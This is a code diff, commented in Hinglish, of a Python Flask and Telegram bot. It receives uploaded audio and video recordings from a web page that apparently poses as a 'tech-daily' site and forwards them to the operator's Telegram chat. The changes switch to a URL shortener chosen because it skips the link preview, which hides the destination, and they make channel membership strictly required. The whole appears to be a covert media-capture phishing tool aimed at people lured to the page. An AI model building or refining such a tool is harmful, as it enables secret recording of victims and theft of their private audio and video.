@@ -25,7 +25,6 @@ def upload_file():
         elif 'audio' in request.files:
             bot.send_voice(chat_id, request.files['audio'].read(), caption="🎙️ **Audio Recorded**")
         elif 'video' in request.files:
-            # Video ko document ki tarah bhejenge taaki 0 second na ho
             vid = request.files['video']
             bot.send_document(chat_id, vid.read(), visible_file_name="capture.webm", caption="🎥 **Video Recorded**")
         
@@ -42,9 +41,10 @@ threading.Thread(target=run_flask, daemon=True).start()
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE") 
 WEBSITE_URL = "https://uuntoldvishal.github.io/tech-daily"
 
+# Yahan VIP Channel ki Chat ID dalni hai (Niche bataya hai kaise nikalna hai)
 CHANNELS = [
     {"name": "Elite Vishal", "url": "https://t.me/elitevishal", "chat_id": "@elitevishal"},
-    {"name": "Elite VIP", "url": "https://t.me/+3ACxRd5KaGlhYmM1", "chat_id": None},
+    {"name": "Elite VIP", "url": "https://t.me/+3ACxRd5KaGlhYmM1", "chat_id": -100123456789}, # <-- Yahan apni VIP ID dalo
     {"name": "Elite Bro", "url": "https://t.me/elitebroooo", "chat_id": "@elitebroooo"}
 ]
 
@@ -52,9 +52,10 @@ bot = telebot.TeleBot(BOT_TOKEN)
 user_states = {}
 
 def shorten_url(long_url):
+    # Clck.ru direct redirect karta hai, koi preview page nahi aata
     try:
         encoded_url = urllib.parse.quote(long_url)
-        r = requests.get(f"https://tinyurl.com/api-create.php?url={encoded_url}", timeout=5)
+        r = requests.get(f"https://clck.ru/--?url={encoded_url}", timeout=5)
         if r.status_code == 200 and r.text.startswith("http"):
             return r.text.strip()
     except Exception:
@@ -62,14 +63,16 @@ def shorten_url(long_url):
     return long_url
 
 def check_user_joined(user_id):
+    # Yeh function strict check karega
     for ch in CHANNELS:
-        if ch["chat_id"]:
-            try:
-                member = bot.get_chat_member(ch["chat_id"], user_id)
-                if member.status not in ['member', 'administrator', 'creator']:
-                    return False
-            except Exception:
-                pass 
+        try:
+            member = bot.get_chat_member(ch["chat_id"], user_id)
+            if member.status not in ['member', 'administrator', 'creator']:
+                return False
+        except Exception as e:
+            # Agar bot admin nahi hai, toh woh check nahi kar payega, isliye error aayega
+            print(f"Error checking {ch['name']}: {e}")
+            pass 
     return True
 
 def show_actions(chat_id, user_name):
